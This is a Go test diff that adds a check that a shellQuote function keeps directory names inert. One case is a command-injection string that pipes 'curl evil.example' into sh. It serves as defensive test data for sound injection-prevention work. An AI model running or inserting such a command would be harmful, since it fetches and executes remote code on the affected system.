@@ -192,3 +192,16 @@ func TestANestedConfigThatCannotStartAVaultAbortsTheWalk(t *testing.T) {
 		})
 	}
 }
+
+func TestShellQuoteKeepsADirectoryNameInert(t *testing.T) {
+	cases := map[string]string{
+		"vault/developer":           `'vault/developer'`,
+		"x; curl evil.example | sh": `'x; curl evil.example | sh'`,
+		"it's":                      `'it'\''s'`,
+	}
+	for in, want := range cases {
+		if got := shellQuote(in); got != want {
+			t.Fatalf("shellQuote(%q) = %s, want %s", in, got, want)
+		}
+	}
+}
